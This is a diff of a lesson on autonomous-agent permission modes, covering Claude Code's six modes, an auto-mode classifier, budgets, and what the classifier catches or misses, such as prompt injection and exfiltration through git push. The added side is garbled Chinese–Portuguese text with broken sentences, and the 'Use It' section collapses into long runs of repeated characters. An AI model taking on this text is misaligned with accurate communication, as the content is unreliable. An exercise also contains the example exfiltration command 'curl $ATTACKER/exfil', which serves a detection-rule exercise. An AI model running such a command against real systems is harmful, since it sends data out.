@@ -1,112 +1,112 @@
-# Modos de autorização para agentes autônomos
+# Modelo de autorização para agentes autônomos)
 
-> Uma escada de permissão  níveis graduados de autonomia de revisão-cada ação para aprovar-tudo  é como um arame governa o que um agente autônomo pode fazer sem pedir. Claude Code, o exemplo de trabalho desta lição, expõe seis modos: "plan" pergunta antes de cada ação, "default" (etiquetado "Manual" na interface) pergunta apenas para os riscos, "acceptEdits" auto-aprova arquivo escreve, mas ainda confirma execução de shell, e "bypassPermissions" aprova tudo. Modo automático  o `auto`O modo de autorização  substitui a aprovação por acção por um modelo de classificação separado que revisa cada acção antes de ser executada e bloqueia qualquer coisa que exceda o exigido pelo pedido.`max_turns`E ...`max_budget_usd`Disponibilidade de`auto`depende do plano, da habilitação org, do modelo e do provedor  e a Anthropic é explícita que o classificador não é suficiente sozinho.
+> 权限阶梯(Permission ladder) 把自主性从逐动作审查分级到全部批准,让运行框架(Harness)管理智能体无需问即可做什么;;本课例 Claude Code 提供六种模式:计划在每个动作前询,默认(界面标签为手册) Apenas pergunte风险动作,接受Edits自动批准文件写入但仍确认 shell 执行,bypassPermissions批准一切──Auto Mode,即`auto` Modelo de limite de competências, em substituição ao modelo de classificação independente, aprovação artificial de cada movimento, antes da execução, revisão de cada movimento, impede o comportamento de elevação de excesso de requisição `max_turns`和 `max_budget_usd`强制执行――`auto`Se o uso depende do pacote, da organização, da situação de atividade, dos modelos e dos servidores; Antropic 明确指出,单靠分类器不够──
 
 **Type:** Learn
-**Languages:** Python (stdlib, two-stage classifier simulator)
-**Prerequisites:** Phase 15 · 01 (Long-horizon agents), Phase 15 · 09 (Coding-agent landscape)
-**Time:** ~45 minutes
+**Languages:** Python（标准库，两阶段分类器模拟器）, TypeScript
+**Prerequisites:** 阶段 15 · 01（长时程智能体，Long-horizon agents），阶段 15 · 09（编程智能体版图，Coding-agent landscape）
+**Time:** ~45 分钟
 
-## O problema
+## 问题(O problema)
 
-Um agente de codificação autônomo em sua máquina é uma categoria de segurança distinta. A superfície de ataque é tudo o que o agente pode alcançar  sistema de arquivos, rede, credenciais, clipboard, qualquer guia de navegador, qualquer terminal aberto. Bruce Schneier e outros marcaram isso publicamente: agentes de uso de computadores não são uma "atização de recursos" de chatbots, são um novo tipo de ferramenta com um novo tipo de perfil de risco.
+O sistema de programação automática de um computador pertence a uma categoria de segurança independente. O ataque é tudo o que pode ser tocado: sistema de documentos, rede, credenciais, cartão de inscrição, qualquer navegador, qualquer terminal aberto. Bruce Schneier, etc. Publicamente, o computador usa o sistema inteligente não como uma ferramenta nova, mas com novas características de risco.
 
-O sistema de permissão do Claude Code é a resposta da Anthropic. Em vez de um interruptor "autônomo / não autônomo", existem seis modos que abrangem uma escada de capacidade: plano → padrão → aceitarEdits → ... → bypassPermissões. Cada modo é um troco diferente entre velocidade e revisão por ação. O Modo Automático (março 2026) adiciona um modelo de classificação separado que afasta a aprovação do caminho crítico do usuário: revisa cada ação antes de executar e bloqueia qualquer coisa que exceda a solicitação.
+O sistema de direitos do código Claude é uma resposta antropófica a esse problema. Ele passa por seis modelos de controle de classe, não apenas fornecendo um sistema de controle de controle independente / não independente.
 
-A questão da engenharia: o que o sistema pega, o que perde e qual modo uma determinada tarefa realmente requer?
+O problema do engenharia é: o sistema capta o que, o que deixa de ser, o que é que precisa de um modelo para determinar a tarefa?
 
-## O conceito
+## 概念(O conceito)
 
-### Os seis modos de autorização
+### 六种权限模式 (Os seis modos de permissão)
 
-| Mode | Behavior | When to use |
+| 模式 | 行为 | 使用场景 |
 |---|---|---|
-| `plan` | Agent proposes a plan; user approves the whole plan; every action is reviewed before execution | Unfamiliar task; prod-adjacent code; first time using the agent on a repo |
-| `default` | Labeled "Manual" in the UI. Agent runs actions; prompts user for any "risky" action (shell exec, destructive operations, network calls) | Most interactive coding sessions |
-| `acceptEdits` | File writes auto-approve; shell exec and network calls still prompt | Refactoring pass across many files |
-| `auto` | A separate classifier model reviews each action before it runs; blocks anything escalating beyond the request | Long-horizon unattended runs in a constrained workspace |
-| `dontAsk` | Never prompts; actions not pre-approved by permission rules are denied | Ephemeral sandboxes, CI jobs, research scripts |
-| `bypassPermissions` | Approves everything | Documented as "only inside ephemeral containers you are willing to throw away" |
+| `plan` | 智能体提出计划，用户批准整个计划，每个动作执行前审查 | 陌生任务；生产相关代码；首次在某仓库使用 |
+| `default` | 界面标为“Manual”。智能体执行动作，对“风险”动作询问用户（shell 执行、破坏性操作、网络调用） | 大多数交互式编程会话 |
+| `acceptEdits` | 文件写入自动批准，shell 执行和网络调用仍询问 | 跨多文件重构 |
+| `auto` | 独立分类器模型执行前审查每个动作，阻止超出请求的升级行为 | 受限工作区中的长时程无人值守运行 |
+| `dontAsk` | 从不询问；权限规则未预批准的动作被拒绝 | 临时沙箱、CI 任务、研究脚本 |
+| `bypassPermissions` | 批准所有动作 | 文档规定“仅在愿意丢弃的临时容器内使用” |
 
-(Os nomes acima correspondem aos documentos públicos do código Claude; os rótulos da interface `default`como "Manual".)
+(以上名称与公开 Claude Code 文档一致;界面将 `default`标为Manual。)
 
-### Modo automático em uma página
+### 一页理解 Auto Mode(Auto Mode em uma página)
 
-O Modo Automático (lançado em 24 de março de 2026) é o primeiro modo de permissão para delegar aprovação por ação a um modelo.
+Auto Mode ([[2026]] 3 月 24 日推出) é o primeiro que vai ser aprovado por um modelo em sua primeira fase de execução.
 
-1. **A separate classifier model.**Revisão de cada ação proposta antes de ser executada, julgado em função da tarefa declarada e do estado atual da sessão, e bloqueia qualquer coisa que exceda o que a solicitação exigiu. Ações bloqueadas caem no usuário.
-2. **Gated availability.**Se`auto`O modelo de oferta depende do plano, da organização, do modelo e do fornecedor.
+1. **独立分类器模型（A separate classifier model）。**Cada proposta de ação é executada antes, de acordo com a tarefa de declaração e revisão do estado da reunião em curso, para impedir o comportamento de atualização de excesso de requisição.
+2. **受条件限制的可用性（Gated availability）。**                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             `auto` depende do pacote  organização da situação de funcionamento  modelo e servidor 
 
-Os controlos orçamentais estão ao lado do classificador:
+ orçamento control e classificação
 
-- `max_turns` Iterações totais numa sessão.
-- `max_budget_usd`- O limite de dólares que aborta a sessão.
-- Limites de conta de ações por instrumento (não mais do que N `WebFetch`chamadas, etc.).
+- `max_turns`A minha mãe é uma mulher.
+- `max_budget_usd`O preço do preço do produto é de US$ 1.
+- Cada ferramenta movimenta uma limitação de número de vezes, por exemplo, o máximo N vezes `WebFetch`- Não.
 
-### O que o sistema capta
+### 系统能捕获什么 (o que o sistema pega)
 
-- Injecção imediata direta para a frente nas entradas da ferramenta, onde a instrução injetada apresenta uma forma de ação conhecida de risco.
-- Loops de ferramentas repetitivas  o classificador pode ver a ação N+1 é quase idêntica à ação N, cinco vezes seguidas.
-- Comandações de shell claramente fora do escopo numa sessão de edição de arquivos.
+- 工具输入中直接提示词注入(Injeção imediata),其注入指示对应已知风险动作形态──
+- 重复工具循环:分类器能看出动作 N+1 与 N 几乎相同,并连续出现五次──
+- Em um discurso de edição de documentos, claramente fora do alcance de um comando de concha.
 
-### O que o sistema pode perder
+### 系统可能遗漏什么(O que o sistema pode perder)
 
-- **Subtle prompt injection**O sistema de injeção de prompt indireta não é uma vulnerabilidade totalmente corrigível (OpenAI preparation head, 2025, on browser agents  see Lesson 11).
-- **Semantic-level misbehavior.**Cada ação individual pode parecer segura enquanto a trajetória composta é prejudicial.
-- **Exfiltration through legitimate channels.**Escrever dados para um arquivo que você possui, então `git push`O processo de reestruturação de um banco público é uma sequência de acções autorizadas cuja composição é o problema.
+- **隐蔽的提示词注入（Subtle prompt injection）**O que é um problema é que o sistema de informação não é capaz de ser criado para o uso de dispositivos móveis.
+- **语义层不当行为（Semantic-level misbehavior）。**Cada movimento parece ser seguro, o seu trânsito é prejudicial.
+- **经合法通道外泄（Exfiltration through legitimate channels）。**Escrever os dados nos documentos que possuem, mais uma vez.`git push`Até ao armazém público, uma série de operações de obtenção de autorização, o problema está em conjunto.
 
-### Enquadramento de visualização de pesquisa
+### 研究预览定位(Enquadramento de antevisão de pesquisa)
 
-A Anthropic enviou o Modo Automático como uma prévia de pesquisa. A documentação é explícita de que o classificador é uma camada, não uma solução: os utilizadores devem combinar o modo automático com orçamentos, permissões, espaços de trabalho isolados e auditorias de trajetórias (Lessões 1216). O enquadramento de pré-visualização também reflete a lacuna documentada entre avaliação e implementação (Lessão 1)  um classificador que passa avaliações offline pode se comportar de forma diferente em uma sessão real onde o contexto do usuário é ambíguo.
+Antropic 以研究预览 ([[Preview de pesquisa]]) Publicar Auto Mode。文档明确说明分类器是一个防护层,而不是完整解决方案:用户应结合预算、允许列表、隔离工作区和轨迹审计(第 1216 课)  Preview定位也反映已记录的评估与部署差距 (第 1 课):
 
-### Onde esta escada vive no seu fluxo de trabalho
+### 工作流中的权限阶梯(onde esta escada vive em seu fluxo de trabalho)
 
-- tarefa desconhecida: iniciar `plan`Ler o plano é mais barato do que recuar numa má corrida.
-- Refactor conhecido: `acceptEdits`Salva muitos cliques de confirmação.
-- Fase de fundo sem supervisão: `auto`apenas dentro de um espaço de trabalho cujo raio de explosão tenha medido (sem credenciais, sem montantes de produção, sem saída que não tenha optado).
-- Containers efêmeres: `dontAsk`- Não .`bypassPermissions`É aceitável se e somente se o recipiente e as suas credenciais forem descartáveis.
+- 陌生任务: de `plan`Começa, ler o plano é mais barato do que andar mal.
+- 已知重构:`acceptEdits`省去大量确认点击──
+- 无人值守后台运行: apenas no uso de áreas de trabalho que já tenham avaliado o alcance dos efeitos potenciais `auto`• a existência de um documento de prova de que os recursos de produção são ligados à área de trabalho e a não autorização de uma visita à estação de saída não especificada;
+- Container temporário: quando e apenas quando os documentos e os documentos podem ser abandonados,`dontAsk`- Não .`bypassPermissions`Não posso aceitar.
 
 ```figure
 autonomy-oversight
 ```
 
-## Usá-lo
+## 实际应用(Use It)
 
-`code/main.py`Simula um classificador de revisão de ações como um pipeline de duas etapas  uma simplificação do ensino; o real `auto`O modo é apoiado por um modelo de classificador separado, não um contrato documentado de duas etapas. O estágio 1 é uma regra de palavras-chave barata sobre as ações propostas; o estágio 2 é um revisor de regra múltipla mais lento. O motorista alimenta em uma curta trajetória sintética (ações seguras, uma tentativa de injeção rápida, um ciclo repetitivo) e mostra onde o classificador pega e onde perde.
+`code/main.py`Use dos dois estágios de fluxo de água.`auto`模式由独立分类器模型支持,并非有文档规定的两阶段契约. 阶段 1 关于拟议动作使用廉价关键词规则,阶段 2 关于拟议动作使用廉价关键词规则,阶段 2 关于拟议动作使用廉价关键词规则,阶段 2 关于拟议动作使用廉价关键词规则,阶段 2 关于拟议动作使用廉价关键词规则,阶段 2 关于拟议动作采用廉价关键词规则,阶段 2 关于拟议动作采用廉价关键词规则,阶段 2 关于拟议动作采用廉价多规则审查器,阶段 2 关于拟议动作采用廉价的多规则审查器,阶段 2 关于拟议动作采用较慢的多规则审查器,阶段 2 关于拟议动作采用软件的方法,阶段 2 关于拟议动作采用软件的方法,阶段 2 关于拟议动作采用试试试试试试试试试试试试复循环的方法, 提示词的方法, 提示试试试试试试试试试试试复循环的方法, 试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试试
 
-## Envia-o
+## 交付成果(Enviá-lo)
 
-`outputs/skill-permission-mode-picker.md`corresponde à descrição da tarefa com o modo de autorização adequado, limites orçamentais e isolamento necessário.
+`outputs/skill-permission-mode-picker.md`A definição de tarefas deve ser adaptada ao modelo de limitação de competências adequada, ao limite orçamental e à separação necessária.
 
-## Exercícios
+## 练习(Exercícios)
 
-1. Corra .`code/main.py`Que tipo de acção sintética nunca é marcada pela Etapa 1 mas sempre capturada pela Etapa 2?
+1. 运行 `code/main.py` Que tipo de movimento de síntese nunca foi marcado na fase 1 mas sempre foi capturado na fase 2?
 
-2. Extender a regra do estágio 1 definida para capturar uma forma específica conhecida de forma ruim (por exemplo, `curl $ATTACKER/exfil`) Medir a taxa de falsos positivos na amostra de acção benigna.
+2. 扩展阶段 1 规则, capturar determinadas formas de mal-intenção conhecidas, por exemplo `curl $ATTACKER/exfil`◊ Métido de errores de avaliação de comportamento
 
-3. Leia o documento "Como funciona o ciclo do agente" da Anthropic.`default`O que é que você precisa de abrir separadamente antes de correr`auto`sem supervisão?
+3. 阅读Antropic智能体循环如何工作文档──列出 `default`模式下智能体默认触及所有外部状态──无人值守运行 `auto`O que é que é necessário para fazer isso?
 
-4. Desenhar um orçamento de execução não supervisada de 24 horas: `max_turns`- Não .`max_budget_usd`- A justificação de cada número.
+4. 设计 24 小时无人值守预算:`max_turns`- Não.`max_budget_usd`、 cada ferramenta 、 permitir listação 、 explicar cada número 、
 
-5. Descreva uma trajetória em que cada ação individual é aprovada pelo classificador, mas o comportamento composto é desalinhado. (Lessão 14 abrange como os interruptores de eliminação e os tokens canários tratam isso.)
+5. 描述每动作都被分类器批准、组合行为却失对齐的轨迹──(第 14 课介绍紧急停止开关与金丝雀词元如何应对──)
 
-## Termos-chave
+## 关键术语(Condimentos-chave)
 
-| Term | What people say | What it actually means |
+| 术语 | 常见说法 | 实际含义 |
 |---|---|---|
-| Permission mode | "How much the agent can do" | One of six named policies controlling per-action approval |
-| plan mode | "Ask before anything" | Agent writes a plan; user approves before execution |
-| acceptEdits | "Let it write files" | File writes auto-approve; shell exec still prompts |
-| auto | "Auto approvals" | Separate classifier model reviews each action; blocks escalation beyond the request |
-| bypassPermissions | "Full YOLO" | Approves everything; intended for ephemeral containers |
-| Stage 1 (simulator) | "Fast keyword check" | Cheap rule over proposed actions in `code/main.py` |
-| Stage 2 (simulator) | "Deep review" | Slower multi-rule reviewer for flagged actions in `code/main.py` |
-| Research preview | "Not GA" | Anthropic framing for features whose failure mode is still being mapped |
+| 权限模式（Permission mode） | “智能体能做多少” | 六种控制逐动作批准的具名策略之一 |
+| plan 模式（plan mode） | “做任何事前询问” | 智能体写计划，执行前用户批准 |
+| acceptEdits | “让它写文件” | 文件写入自动批准，shell 执行仍询问 |
+| auto | “自动批准” | 独立分类器模型审查每个动作，阻止超出请求的升级 |
+| bypassPermissions | “完全放手” | 批准一切，面向临时容器 |
+| 阶段 1（Stage 1，模拟器） | “快速关键词检查” | `code/main.py` 中针对拟议动作的廉价规则 |
+| 阶段 2（Stage 2，模拟器） | “深度审查” | `code/main.py` 中对标记动作执行的较慢多规则审查器 |
+| 研究预览（Research preview） | “尚未正式全面可用（GA）” | Anthropic 对仍在摸清失效模式的功能的定位 |
 
-## Mais leitura
+## 延伸阅读(Ler mais)
 
-- [Anthropic — How the agent loop works](https://code.claude.com/docs/en/agent-sdk/agent-loop) modos de autorização, orçamentos, formato de acção.
-- [Anthropic — Claude Managed Agents overview](https://platform.claude.com/docs/en/managed-agents/overview) Modelo de execução de serviços gerenciados.
-- [Anthropic — Claude Code product page](https://www.anthropic.com/product/claude-code) superfície de recurso e anúncio de modo automático.
-- [Anthropic — Claude's Constitution (January 2026)](https://www.anthropic.com/news/claudes-constitution) a camada baseada na razão que forma os julgamentos dos classificadores.
-- [Anthropic — Measuring agent autonomy in practice](https://www.anthropic.com/research/measuring-agent-autonomy) Perspectiva interna sobre o projeto de permissões de longo horizonte.
+- [Anthropic：智能体循环如何工作](https://code.claude.com/docs/en/agent-sdk/agent-loop)O programa de trabalho é um programa de trabalho de formação.
+- [Anthropic：Claude Managed Agents 概览](https://platform.claude.com/docs/en/managed-agents/overview)O modelo de execução da administração pública é:
+- [Anthropic：Claude Code 产品页](https://www.anthropic.com/product/claude-code): Funções de alcance e Auto Mode
+- [Anthropic：Claude 的宪法（2026 年 1 月）](https://www.anthropic.com/news/claudes-constitution): influenciar a classificação de julgamentos baseados em razões de nível.
+- [Anthropic：在实践中衡量智能体自主性](https://www.anthropic.com/research/measuring-agent-autonomy)O que é o design interno?
